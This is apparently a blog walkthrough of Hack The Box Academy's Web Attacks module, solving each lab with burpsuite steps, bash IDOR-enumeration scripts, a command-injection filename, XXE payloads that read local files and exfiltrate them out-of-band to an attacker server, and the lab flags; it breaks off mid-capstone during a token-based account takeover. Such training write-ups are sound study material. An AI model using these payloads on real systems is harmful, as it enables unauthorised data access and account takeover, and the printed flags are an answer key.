@@ -1,0 +1,1217 @@
+# HTB Labs: Part 30 - Web Attacks - Full Solutions
+
+source: https://3bdo-fathi.github.io/posts/htb-academy-part-30-web-attacks/
+
+Series navigation (top of a post). Styles live in assets/css/editorial.css 
+
+Welcome to Part 30 of our hands-on walkthrough series covering the Hack The Box (HTB) Academy Certified Penetration Testing Specialist (CPTS) track. This series breaks down offensive tradecraft from initial enumeration to privilege escalation, network pivoting, and Active Directory exploitation, focused on underlying mechanics and practical remediation.
+
+In this installment, we conduct an exhaustive technical deep-dive into Web Attacks (Tier II • Medium • Offensive). We break down the underlying mechanics of HTTP request smuggling, Cross-Site Request Forgery (CSRF), Insecure Direct Object References (IDOR), XML External Entity (XXE), and parameter tampering, dissect hands-on offensive vectors, analyze realistic defensive telemetry, and walk through the lab exercises step-by-step with practical methodology notes.
+
+## Module Specifications & Target Architecture
+
+| Attribute | Specification |
+
+| Module Name | Web Attacks |
+
+| Official HTB Academy Track | https://academy.hackthebox.com/module/134 |
+
+| Curriculum Tier & Difficulty | Tier II • Medium |
+
+| Certification Pathway | HTB Certified Penetration Testing Specialist (CPTS) (Part 30 of 41) |
+
+| Author & Technical Attribution | Abdulrahman M. Fathi (0x3bdo) |
+
+| Content Focus | Hands-on Walkthrough & Remediation |
+
+## Key Technical Takeaways
+
+- IDOR Vulnerabilities: Modifies numeric and GUID references in request parameters to access and modify unauthorized user resources.
+
+- CSRF Exploitation: Crafts weaponized HTML forms that trick authenticated victim browsers into executing unwanted state-changing actions.
+
+- Request Smuggling: Exploits discrepancies in frontend and backend HTTP request length handling (`Content-Length` vs `Transfer-Encoding`).
+
+- Parameter Tampering: Manipulates hidden form fields, cookies, and JSON parameters to bypass business logic and access control gates.
+
+- Comprehensive Remediation: Implements robust anti-CSRF tokens, SameSite cookie attributes, and indirect reference maps.
+
+## Executive Summary & Assessment Scope
+
+Web application vulnerabilities encompass a diverse spectrum of logic, architectural, and protocol-level flaws that can compromise user sessions and backend infrastructure.
+
+This module provides a detailed technical exploration of essential web attacks. We analyze IDOR data exposure, craft CSRF exploitation chains, dissect HTTP request smuggling mechanics, and solve all lab challenges with complete flag solutions.
+
+## Hands-on Lab Walkthrough & Methodology
+
+### Web Attacks
+
+Lab Question (Page 1): Try to use what you learned in this section to access the ‘reset.php’ page and delete all files. Once all files are deleted, you should get the flag.
+
+Flag / Answer: `HTB{4lw4y5_c0v3r_4ll_v3rb5}`
+
+#### Technical Methodology & Exploit Execution:
+
+we will use burpsuite.
+We can access burpsuite via either entering
+burpsuite
+in the pwnbox terminal, or opening it with the icon:
+
+We go to burpsuite proxy, and open the browser, settings the interceptor off:
+In the browser url, we go to the website via entering:
+`http://<target-IP>:<target-port>`
+
+This is the website.
+
+[img: Figure 1.1 — Lab execution and output verification (Page 1)]
+
+[img: Figure 1.2 — Lab execution and output verification (Page 1)]
+Figure 1.2 — Lab execution and output verification (Page 1)
+
+Opening notes.txt wont get us everywhere, and when attempting to select
+‘Reset’:
+
+We are requested to enter credentials
+
+So let’s set the interceptor on, and click on ‘Reset’ again:
+
+And this is the captured http request, it is a GET request.
+Let’s change the ‘GET’ to ‘OPTIONS’ and see what happens:
+
+We get to a blank page:
+
+[img: Figure 2.1 — Lab execution and output verification (Page 2)]
+Figure 2.1 — Lab execution and output verification (Page 2)
+
+[img: Figure 2.2 — Lab execution and output verification (Page 2)]
+Figure 2.2 — Lab execution and output verification (Page 2)
+
+[img: Figure 2.3 — Lab execution and output verification (Page 2)]
+Figure 2.3 — Lab execution and output verification (Page 2)
+
+Maybe it means the files were deleted?
+Let’s get again to the main page:
+
+Here is the flag.
+
+- note – the ‘OPTIONS’ method describes the communication options for the
+target resource. *
+
+[img: Figure 3.1 — Lab execution and output verification (Page 3)]
+Figure 3.1 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.2 — Lab execution and output verification (Page 3)]
+Figure 3.2 — Lab execution and output verification (Page 3)
+
+### Bypassing Security Filters
+
+Lab Question (Page 4): To get the flag, try to bypass the command injection filter through HTTP Verb Tampering, while using the following filename: file; cp /flag.txt ./
+
+Flag / Answer: `HTB{b3_v3rb_c0n51573n7}`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off from previous question (different
+session though so the IP and port will be different here) – we can type file we
+wish to add, and then type enter to add it to the system. here is an example:
+
+Let’s try to add something a little more ‘sophisticated’ – let’s try to add
+‘yigritte;’:
+
+Malicious request Denied! We can not add a file with ‘;’ character in it.
+Let’s try to add it again, this time with interceptor on:
+
+[img: Figure 4.1 — Lab execution and output verification (Page 4)]
+Figure 4.1 — Lab execution and output verification (Page 4)
+
+[img: Figure 4.2 — Lab execution and output verification (Page 4)]
+Figure 4.2 — Lab execution and output verification (Page 4)
+
+Now, we right click on the request
+
+And select ‘Change request method’:
+
+[img: Figure 5.1 — Lab execution and output verification (Page 5)]
+Figure 5.1 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.2 — Lab execution and output verification (Page 5)]
+Figure 5.2 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.3 — Lab execution and output verification (Page 5)]
+Figure 5.3 — Lab execution and output verification (Page 5)
+
+The method is now POST
+*IMPORTANT! Do not change the method from get to post manually, as the
+parameter location also has to be re-set from directly in the URL, to the request
+body. (as POST method doesn’t supports url parameter (i.e ‘?para=value’)) –
+changing the method manually WILL NOT work. *
+Let’s enter ‘forward and see the result:
+
+File added!
+We bypassed the ‘special characters’ security mechanism and can proceed with
+command injection.
+
+The next ‘file’ will be ‘file; cp /flag.txt ./’:
+
+Doing the same procedure:
+
+[img: Figure 6.1 — Lab execution and output verification (Page 6)]
+Figure 6.1 — Lab execution and output verification (Page 6)
+
+[img: Figure 6.2 — Lab execution and output verification (Page 6)]
+Figure 6.2 — Lab execution and output verification (Page 6)
+
+Forward..
+
+Here is the flag – let’s open it:
+
+[img: Figure 7.1 — Lab execution and output verification (Page 7)]
+Figure 7.1 — Lab execution and output verification (Page 7)
+
+[img: Figure 7.2 — Lab execution and output verification (Page 7)]
+Figure 7.2 — Lab execution and output verification (Page 7)
+
+[img: Figure 7.3 — Lab execution and output verification (Page 7)]
+Figure 7.3 — Lab execution and output verification (Page 7)
+
+### Mass IDOR Enumeration
+
+Lab Question (Page 8): Repeat what you learned in this section to get a list of documents of the first 20 user uid’s in /documents.php, one of which should have a ‘.txt’ file with the flag.
+
+Flag / Answer: `HTB{4ll_f1l35_4r3_m1n3}`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s enter the target website in a burpsuite browser:
+`http://<target-IP>:<target-port>`
+
+It is a employee management website. Let’s select documents,while the
+interceptor on:
+
+[img: Figure 8.1 — Lab execution and output verification (Page 8)]
+Figure 8.1 — Lab execution and output verification (Page 8)
+
+[img: Figure 8.2 — Lab execution and output verification (Page 8)]
+Figure 8.2 — Lab execution and output verification (Page 8)
+
+We see the parameter ‘uid=1’ being passed in the POST request. Let’s forward
+that request:
+
+We will get Invoice ‘1_09_2021’ and Report ‘1_10_2021’ . There will be nothing
+interesting in those files.
+
+Let’s try to intercept the request again, but this time we will set ‘uid=2’, to get
+the documents of another employee:
+
+It will get us to a page that seemingly looks identical but with the Invoice
+‘2_09_2021’ and Report ‘2_10_2021’ (instead of 1). (no screenshots as the
+page is absolutely identical to ‘uid=1’ equivalent. There is no new value in such
+a screenshot).
+Now, inspecting all the ‘uid’ of values 3-20 will be tedious. So we will automate.
+There are 2 methods of possible automation processes.
+
+[img: Figure 9.1 — Lab execution and output verification (Page 9)]
+Figure 9.1 — Lab execution and output verification (Page 9)
+
+[img: Figure 9.2 — Lab execution and output verification (Page 9)]
+Figure 9.2 — Lab execution and output verification (Page 9)
+
+Method 1: we will use burpsuite intruder (for more information about the
+burpsuite intruder you can refer to the ‘Using Web Proxies’ module’s writeup –
+section of ‘Burp Intruder’ – page 12).
+Either way for our purpose we will select the ‘§BUZZ§’ on ‘uid’ parameter:
+
+And the wordlist will be a file ‘ids.txt’ containing the numbers 1 to 20,
+generated using the bash script:
+for i in {1..20}; do
+
+```
+1
+2
+echo $i >> ids.txt;
+done
+```
+
+And when ready, we start the attack:
+
+[img: Figure 10.1 — Lab execution and output verification (Page 10)]
+Figure 10.1 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.2 — Lab execution and output verification (Page 10)]
+Figure 10.2 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.3 — Lab execution and output verification (Page 10)]
+Figure 10.3 — Lab execution and output verification (Page 10)
+
+‘uid=15’ response length is significantly longer than the others. The flag must
+be in there – let’s show its response in the browser (right click  →  show
+response in browser):
+
+The flag is right there for the taking:
+
+Method 2: we will use the following bash script:
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+#!/bin/bash
+
+url="http://<target-IP>:<target-port>"
+
+for i in {1..20}; do
+    # Use POST method to retrieve the documents for each uid
+    response=$(curl -s -X POST -d "uid=$i" "$url/documents.php")
+
+    # Find all .pdf and .txt links in the response
+    for link in $(echo "$response" | grep -oP "documents\/.*?\.(pdf|txt)"); do
+        # Download the file (pdf or txt) from the correct path
+        wget -q "$url/$link"
+    done
+done
+```
+
+let’s put it in a file called ‘mass_check.sh’ (I used nano editor for that):
+
+[img: Figure 11.1 — Lab execution and output verification (Page 11)]
+Figure 11.1 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.2 — Lab execution and output verification (Page 11)]
+Figure 11.2 — Lab execution and output verification (Page 11)
+
+, give it the proper permissions, and run:
+
+```
+1
+touch mass_check.sh
+```
+
+nano mass_check.sh
+
+```
+1
+2
+chmod u+x mass_check.sh
+./mass_check.sh
+```
+
+When done running the script, let’s check the downloaded files with
+
+```
+1
+ls
+```
+
+That’s our flag (along with the rest of the pdf downloads). Let’s get it:
+
+```
+1
+cat flag_11dfa168ac8eb2958e38425728623c98.txt
+```
+
+[img: Figure 12.1 — Lab execution and output verification (Page 12)]
+Figure 12.1 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.2 — Lab execution and output verification (Page 12)]
+Figure 12.2 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.3 — Lab execution and output verification (Page 12)]
+Figure 12.3 — Lab execution and output verification (Page 12)
+
+### Bypassing Encoded References
+
+Lab Question (Page 13): Try to download the contracts of the first 20 employee, one of which should contain the flag, which you can read with ‘cat’. You can either calculate the ‘contract’ parameter value, or calculate the ‘.pdf’ file name directly.
+
+Flag / Answer: `HTB{h45h1n6_1d5_w0n7_570p_m3}`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from the previous section (note – the target IP and port
+will be different in the screenshots in this sections than the previous one) –
+
+There is also ‘Contracts’.
+Selecting it – will get to a page where we can download the contract:
+
+Let’s download again, but with interceptor on:
+
+We can see the download request – is a get request with the parameter
+‘contract’ and its value ‘MQ%3D%3D’, at the right side of the screenshot.
+
+[img: Figure 13.1 — Lab execution and output verification (Page 13)]
+Figure 13.1 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.2 — Lab execution and output verification (Page 13)]
+Figure 13.2 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.3 — Lab execution and output verification (Page 13)]
+Figure 13.3 — Lab execution and output verification (Page 13)
+
+At the right side of the screenshot – there is a decode of the value, first URL
+decode, then base64 decode, to the result value of ‘1’ .
+Let’s try to change it to the encoded value of ‘2’ , which will be after base64 then
+URL encodement – the value will be ‘Mg%3D%3D’ . let’s modify:
+
+And forward:
+
+A new pdf was download.
+
+The next task is to automate the process to download the pdfs from all
+employees 1-20. In this section we will skip the intruder method, and continue
+with the bash script only.
+
+Let’s start by creating a file ‘mass_check2.sh’:
+
+```
+1
+touch mass_check2.sh
+```
+
+then – putting the following bash script in it (I used nano editor):
+
+[img: Figure 14.1 — Lab execution and output verification (Page 14)]
+Figure 14.1 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.2 — Lab execution and output verification (Page 14)]
+Figure 14.2 — Lab execution and output verification (Page 14)
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+#!/bin/bash
+
+url="http://<target-IP>:<target-port>"
+
+for i in {1..20}; do
+    # Base64-encode the value of i and then URL-encode the result, ensuring no newline is added
+    contract=$(echo -n "$i" | base64 -w 0 | jq -sRr @uri)
+
+    # Use curl to send GET request and handle content-disposition filename
+    curl -s -O -J "$url/download.php?contract=$contract"
+done
+```
+
+Next, give it execution permission, and run it:
+
+```
+1
+2
+chmod u+x mass_check2.sh
+./mass_check2.sh
+```
+
+When done, let’s take a look at the results. We know the flag value is at one of
+the downloaded pdfs. So whatever is not 0 characters long, that’s the file we
+are looking for:
+wc *.pdf
+
+[img: Figure 15.1 — Lab execution and output verification (Page 15)]
+Figure 15.1 — Lab execution and output verification (Page 15)
+
+*Not all results are shown. *
+There is a result with 30 characters. Let’s see what’s in it:
+
+```
+1
+cat contract_98f13708210194c475687be6106a3b84.pdf
+```
+
+[img: Figure 16.1 — Lab execution and output verification (Page 16)]
+Figure 16.1 — Lab execution and output verification (Page 16)
+
+[img: Figure 16.2 — Lab execution and output verification (Page 16)]
+Figure 16.2 — Lab execution and output verification (Page 16)
+
+### IDOR in Insecure APIs
+
+Lab Question (Page 17): Try to read the details of the user with ‘uid=5’. What is their ‘uuid’ value?
+
+Flag / Answer: `eb4fe264c10eb7a528b047aa983a4829`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from the previous 2 sections:
+
+There is also the option of ‘Edit Profile’ -  let’s click it:
+
+We get to this profile details edit page.
+Let’s try to edit the profile again, this time with burp interceptor on to intercept
+the request:
+
+[img: Figure 17.1 — Lab execution and output verification (Page 17)]
+Figure 17.1 — Lab execution and output verification (Page 17)
+
+[img: Figure 17.2 — Lab execution and output verification (Page 17)]
+Figure 17.2 — Lab execution and output verification (Page 17)
+
+We can observe that we send the role ‘employee’ .. interesting.. let’s forward:
+
+This is the GET request for the profile data, coming after the POST request from
+above. That request also has the ‘role=employee’ cookie parameter.
+
+Now let’s see the request of the profile update:
+
+[img: Figure 18.1 — Lab execution and output verification (Page 18)]
+Figure 18.1 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.2 — Lab execution and output verification (Page 18)]
+Figure 18.2 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.3 — Lab execution and output verification (Page 18)]
+Figure 18.3 — Lab execution and output verification (Page 18)
+
+We can see the value ‘1’ on uid parameter and URL. Attempting to manually
+change them to ‘5’ will not work due to the ‘uuid’ safeguard.
+We also can see it is a PUT method. Let’s instead of changing Employee details,
+let’s try to delete employee number 2- we change the value ‘5’ to ‘2’ in url and
+uid, and change PUT to DELETE (all changes are done manually):
+
+‘Deleting employees is for admins only’ . What it implies, that it has another
+role, ‘admin’ . We will once again go to the ‘Edit Profile’ GET request, we will set
+the URL as 5, and change the role from ‘employee’ to ‘admin’ . We will do it in
+the burpsuite repeater:
+
+Bypass worked! We have access to employee number 5 details, including its
+uuid.
+
+[img: Figure 19.1 — Lab execution and output verification (Page 19)]
+Figure 19.1 — Lab execution and output verification (Page 19)
+
+[img: Figure 19.2 — Lab execution and output verification (Page 19)]
+Figure 19.2 — Lab execution and output verification (Page 19)
+
+### Chaining IDOR Vulnerabilities
+
+Lab Question (Page 20): Try to change the admin’s email to ‘flag@idor .htb’, and you should get the flag on the ‘edit profile’ page.
+
+Flag / Answer: `HTB{1_4m_4n_1d0r_m4573r}`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off from the previous section – let’s
+device a bash script that will automate the process for id values of 1-100:
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+#!/bin/bash
+
+# Define the IP and port once
+host="<target-IP>:<target-port>"
+
+url="http://$host/profile/api.php/profile"
+referer="http://$host/profile/index.php"
+cookie="role=admin"
+
+for x in {1..100}; do
+    # Send the GET request
+    response=$(curl -s --compressed "$url/$x" \
+        -H "Host: $host" \
+        -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.6312.122 Safari/537.36" \
+        -H "Accept: */*" \
+        -H "Referer: $referer" \
+        -H "Accept-Encoding: gzip, deflate, br" \
+        -H "Accept-Language: en-US,en;q=0.9" \
+        -H "Cookie: $cookie" \
+        -H "Connection: close" | tr -d '\0')
+
+    # Check if the response contains the word 'admin'
+    if echo "$response" | grep -q "admin"; then
+        echo "Response for x=$x contains 'admin':"
+        echo "$response"
+    fi
+done
+```
+
+the script will send the GET request to all ids of 1-100, and display the response
+which contains the word admin. That response will contain the admin user
+profile.
+
+We will put that script in a file called ‘mass_check3’, assign that execution
+permissions
+
+```
+1
+chmod u+x mass_check3.sh
+```
+
+and execute:
+
+The admin account belongs to uid=10 profile.
+Let’s edit his profile with burpsuite:
+
+[img: Figure 21.1 — Lab execution and output verification (Page 21)]
+Figure 21.1 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.2 — Lab execution and output verification (Page 21)]
+Figure 21.2 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.3 — Lab execution and output verification (Page 21)]
+Figure 21.3 — Lab execution and output verification (Page 21)
+
+Here is his profile on the browser:
+
+Let’s change:
+
+Let’s update the profile – we will click the ‘Update profile button’ →
+
+[img: Figure 22.1 — Lab execution and output verification (Page 22)]
+Figure 22.1 — Lab execution and output verification (Page 22)
+
+[img: Figure 22.2 — Lab execution and output verification (Page 22)]
+Figure 22.2 — Lab execution and output verification (Page 22)
+
+[img: Figure 22.3 — Lab execution and output verification (Page 22)]
+Figure 22.3 — Lab execution and output verification (Page 22)
+
+We make sure to change the uid and uuid (which we have from the
+mass_check.sh output)
+
+And forward….:
+
+It will take us to the initial edit page, with the flag down below.
+
+[img: Figure 23.1 — Lab execution and output verification (Page 23)]
+Figure 23.1 — Lab execution and output verification (Page 23)
+
+### Local File Disclosure
+
+Lab Question (Page 24): Try to read the content of the ‘connection.php’ file, and submit the value of the ‘api_key’ as the answer .
+
+Flag / Answer: `UTM1NjM0MmRzJ2dmcTIzND0wMXJnZXdmc2RmCg`
+
+#### Technical Methodology & Exploit Execution:
+
+we will start by entering the target website from burpsuite browser:
+`http://<target-IP>`
+*in this section the target machine has only IP , and the website is running on
+default http port 80. *
+
+It get us to a contact from.
+Let’s fill that form and send massage, while having the burpsuite interceptor on:
+
+[img: Figure 24.1 — Lab execution and output verification (Page 24)]
+Figure 24.1 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.2 — Lab execution and output verification (Page 24)]
+Figure 24.2 — Lab execution and output verification (Page 24)
+
+Let’s send the request to a repeater, and see there the response:
+
+‘Check your email jonsnow@gmail.com for further instructions.’ .. let’s see in the
+browser (right click on response  →  show response on browser):
+
+What it means – is that input we entered, found its way to the page display. It
+means we can inject xml (we know it is xml from the request data)payload to
+the web page.
+
+Let’s test that, we will inject the following xml payload:
+<!DOCTYPE email [
+<!ENTITY company “jon snow was here”>
+]>
+
+And the email value will be ‘&company;’
+
+[img: Figure 25.1 — Lab execution and output verification (Page 25)]
+Figure 25.1 — Lab execution and output verification (Page 25)
+
+[img: Figure 25.2 — Lab execution and output verification (Page 25)]
+Figure 25.2 — Lab execution and output verification (Page 25)
+
+[img: Figure 25.3 — Lab execution and output verification (Page 25)]
+Figure 25.3 — Lab execution and output verification (Page 25)
+
+It works. Let’s try to obtain using this technique the connection.php
+<!DOCTYPE email [
+<!ENTITY company SYSTEM “php://filter/convert.base64-
+encode/resource=connection.php”>
+]>
+
+We will notice here there is the ‘SYSTEM’ keyword, which is required in this
+XML script to define external reference.
+And we also wrapped the ‘connection.php’ to base64 encode, that is because
+the file likely contains the special characters ‘</>/&’ which would break the
+injection. So normal retrieval would fail.
+
+- from section’s guide:
+
+*
+
+[img: Figure 26.1 — Lab execution and output verification (Page 26)]
+Figure 26.1 — Lab execution and output verification (Page 26)
+
+[img: Figure 26.2 — Lab execution and output verification (Page 26)]
+Figure 26.2 — Lab execution and output verification (Page 26)
+
+We can observe the base64 encoded output of ‘connection.php’ . let’s take it to
+the decoder:
+
+Here is the API key.
+
+[img: Figure 27.1 — Lab execution and output verification (Page 27)]
+Figure 27.1 — Lab execution and output verification (Page 27)
+
+[img: Figure 27.2 — Lab execution and output verification (Page 27)]
+Figure 27.2 — Lab execution and output verification (Page 27)
+
+### Advanced File Disclosure
+
+Lab Question (Page 28): Use either method from this section to read the flag at ‘/flag.php’. (You may use the CDATA method at ‘/index.php’, or the error-based method at ‘/error’).
+
+Flag / Answer: `HTB{3rr0r5_c4n_l34k_d474}`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off:
+Method 1: we will use the CDATA method – we will put the payload
+‘<!ENTITY joined “%begin;%file;%end;”>’ in a file called ‘xxe.dtd’ in our
+pwnbox:
+
+```
+1
+echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd
+```
+
+then, we run temporary python server on the directory having the ‘xxe.dtd’:
+
+```
+1
+python -m http.server 8080
+```
+
+While the server running, on the repeater we will put the payload:
+
+```
+1
+2
+3
+4
+5
+6
+7
+<!DOCTYPE email [
+<!ENTITY % begin "<![CDATA[">
+<!ENTITY % file SYSTEM "file:///flag.php">
+<!ENTITY % end "]]>">
+<!ENTITY % xxe SYSTEM "http://<attacker-IP>:8000/xxe.dtd">
+%xxe;
+]>
+```
+
+In the request xml, same where the previous xml was in the previous session
+And in the email value we put
+&join;
+
+And send:
+
+[img: Figure 28.1 — Lab execution and output verification (Page 28)]
+Figure 28.1 — Lab execution and output verification (Page 28)
+
+The flag is right there in the response.
+
+Method 2: we will use Error Based XXE
+Let’s take the same request from method 1, add to the path the error directory
+→  ‘/error/submitDetails.php’ . and remove the payload entirely (leaving us only
+with the ‘&joined;’ in the email tag. And send:
+
+*
+*
+
+[img: Figure 29.1 — Lab execution and output verification (Page 29)]
+Figure 29.1 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.2 — Lab execution and output verification (Page 29)]
+Figure 29.2 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.3 — Lab execution and output verification (Page 29)]
+Figure 29.3 — Lab execution and output verification (Page 29)
+
+The error caused the source code display the path in the http response. We can use that. Let’s put the new payload to the ‘xxe.dtd’  in the pwnbox:
+
+```
+1
+2
+3
+<!ENTITY % file SYSTEM "file:///flag.php">
+<!ENTITY % error "<!ENTITY content SYSTEM
+'%nonExistingEntity;/%file;'>">
+```
+
+With echo it might be too problematic so we will enter it with nano editor .
+
+Then we once again run the python server:
+
+```
+1
+python -m http.server 8000
+```
+
+And on the page request we put the xml payload:
+<!DOCTYPE email [
+<!ENTITY % remote SYSTEM “http://`<attacker-IP>`:8000/xxe.dtd”>
+%remote;
+%error;
+]>
+(and the ‘&joined; in the email tag of course)
+
+*
+*
+
+[img: Figure 30.1 — Lab execution and output verification (Page 30)]
+Figure 30.1 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.2 — Lab execution and output verification (Page 30)]
+Figure 30.2 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.3 — Lab execution and output verification (Page 30)]
+Figure 30.3 — Lab execution and output verification (Page 30)
+
+*
+*
+
+And send:
+
+Here is the flag (marked on the response window).
+
+[img: Figure 31.1 — Lab execution and output verification (Page 31)]
+Figure 31.1 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.2 — Lab execution and output verification (Page 31)]
+Figure 31.2 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.3 — Lab execution and output verification (Page 31)]
+Figure 31.3 — Lab execution and output verification (Page 31)
+
+### Blind Data Exfiltration
+
+Lab Question (Page 32): Using Blind Data Exfiltration on the ‘/blind’ page to read the content of ‘/327a6c4304ad5938eaf0efb6cc3e53dc.php’ and get the flag.
+
+Flag / Answer: `HTB{1_d0n7_n33d_0u7pu7_70_3xf1l7r473_d474}`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off, in the burpsuite repeater let’s
+change the path to ‘/blind/submitDetails.php’:
+
+Now to the pwnbox – let’s modify ‘xxe.dtd’ content to:
+<!ENTITY % file SYSTEM “php://filter/convert.base64-
+encode/resource=/327a6c4304ad5938eaf0efb6cc3e53dc.php”>
+<!ENTITY % oob “<!ENTITY content SYSTEM ‘http://`<attacker-IP>`:8000/?content=%file;’>”>
+we will modify with nano editor:
+
+*pay attention we used base64 convert here. *
+Now let’s run python server:
+
+```
+1
+python -m http.server 8000
+```
+
+Now to the request – we will put that in our content:
+
+[img: Figure 32.1 — Lab execution and output verification (Page 32)]
+Figure 32.1 — Lab execution and output verification (Page 32)
+
+[img: Figure 32.2 — Lab execution and output verification (Page 32)]
+Figure 32.2 — Lab execution and output verification (Page 32)
+
+[img: Figure 32.3 — Lab execution and output verification (Page 32)]
+Figure 32.3 — Lab execution and output verification (Page 32)
+
+```
+1
+2
+3
+4
+5
+6
+7
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [
+<!ENTITY % remote SYSTEM "http://<attacker-IP>:8000/xxe.dtd">
+%remote;
+%oob;
+]>
+<root>&content;</root>
+```
+
+And Send:
+
+We dont see anything interesting on the response itself, but on the attacker’s
+server:
+
+We got the content, however as in the xxe.dtd we used the base64 wrap – it is
+
+```
+1
+base64 encoded.
+```
+
+[img: Figure 33.1 — Lab execution and output verification (Page 33)]
+Figure 33.1 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.2 — Lab execution and output verification (Page 33)]
+Figure 33.2 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.3 — Lab execution and output verification (Page 33)]
+Figure 33.3 — Lab execution and output verification (Page 33)
+
+Let’s decode it:
+
+[img: Figure 34.1 — Lab execution and output verification (Page 34)]
+Figure 34.1 — Lab execution and output verification (Page 34)
+
+### Capstone: Skills Assessment
+
+Lab Question (Page 35): Try to escalate your privileges and exploit different vulnerabilities to read the flag at ‘/flag.php’.
+
+Flag / Answer: `HTB{m4573r_w3b_4774ck3r}`
+
+#### Technical Methodology & Exploit Execution:
+
+we will begin with entering the target server web page in the
+burpsuite browser:
+`http://<target-IP>:<target-port>`
+
+Nice and simple login page.
+Let’s login with the provided credentials: ‘htb-student:Academy_student!’ – we
+will make sure to set the burpsuite interceptor on:
+
+Forward  →
+
+[img: Figure 35.1 — Lab execution and output verification (Page 35)]
+Figure 35.1 — Lab execution and output verification (Page 35)
+
+[img: Figure 35.2 — Lab execution and output verification (Page 35)]
+Figure 35.2 — Lab execution and output verification (Page 35)
+
+Forward  →
+
+In this page – we can observe we are directed to ‘/api.php/user/74’ . Let’s send
+the request to a repeater and see what we get:
+
+We get the full details of our user .
+
+[img: Figure 36.1 — Lab execution and output verification (Page 36)]
+Figure 36.1 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.2 — Lab execution and output verification (Page 36)]
+Figure 36.2 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.3 — Lab execution and output verification (Page 36)]
+Figure 36.3 — Lab execution and output verification (Page 36)
+
+Let’s keep it in the repeater for now and move back to the proxy. If we move
+forward on the proxy – it will take us to the dashboard – ‘/profile.php’:
+
+The details obtained in ‘/api.php/user/74’ are presented in the main dashboard
+page.
+
+Back to the repeater, let’s try to change the ‘74’ in the URL path to let’s say.. ‘75’:
+
+We got the details of another user ‘h.ray’.
+
+Let’s automate the process with a bash script that extracts and prints the details
+for all of the usernames for all the ‘uid’s. (after some trial and error – the range
+is 1 to 100):
+
+[img: Figure 37.1 — Lab execution and output verification (Page 37)]
+Figure 37.1 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.2 — Lab execution and output verification (Page 37)]
+Figure 37.2 — Lab execution and output verification (Page 37)
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+#!/bin/bash
+
+url="http://<target-IP>:<target-port>/api.php/user"
+
+for x in {1..100}; do
+    # Send the GET request and print only the response body (suppress headers with -s)
+    response=$(curl -s "$url/$x")
+
+    # Print the response body for this request
+    echo "Response for x=$x:"
+    echo "$response"
+    echo "----------------------------------------"
+done
+```
+
+We will put the script in a file called ‘mass_check4.sh’ (as seen in the
+screenshot above) give it execution permissions and run:
+
+```
+1
+2
+chmod u+x mass_check4.sh
+./masscheck4.sh
+```
+
+[img: Figure 38.1 — Lab execution and output verification (Page 38)]
+Figure 38.1 — Lab execution and output verification (Page 38)
+
+*
+*
+
+That’s a lot of details. Let’s try to look for any admin in it:
+
+```
+1
+./masscheck4.sh | grep -i admin
+```
+
+We’ve found an administrator! ‘a.corrales’ with the uid of 52. let’s try to take
+over his user .
+
+Now, simply change the ‘/api.php/user/74’ to ‘/api.php/user/52’ and proceed
+to ‘a.corrales’ dashboard is a bit unstable so we will not do that.
+Instead – we will go in our usual htb-student account to settings (interceptor
+off):
+
+[img: Figure 39.1 — Lab execution and output verification (Page 39)]
+Figure 39.1 — Lab execution and output verification (Page 39)
+
+[img: Figure 39.2 — Lab execution and output verification (Page 39)]
+Figure 39.2 — Lab execution and output verification (Page 39)
+
+[img: Figure 39.3 — Lab execution and output verification (Page 39)]
+Figure 39.3 — Lab execution and output verification (Page 39)
+
+We have the options to change the password.
+Before we do that – we set the interceptor off again, and change to some
+arbitrary password, let’s say ‘jonsnow’ – and Submit:
+
+We see the first request is to ‘/api.php/token/74’ . Let’s get that to a repeater as
+well, and see what we get in the response:
+
+[img: Figure 40.1 — Lab execution and output verification (Page 40)]
+Figure 40.1 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.2 — Lab execution and output verification (Page 40)]
+Figure 40.2 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.3 — Lab execution and output verification (Page 40)]
+Figure 40.3 — Lab execution and output verification (Page 40)
+
+We got the token of user 74 – meaning ‘htb-student’ token.
+Let’s change ‘74’ to ‘52’ – ‘a.corrales’ user:
+
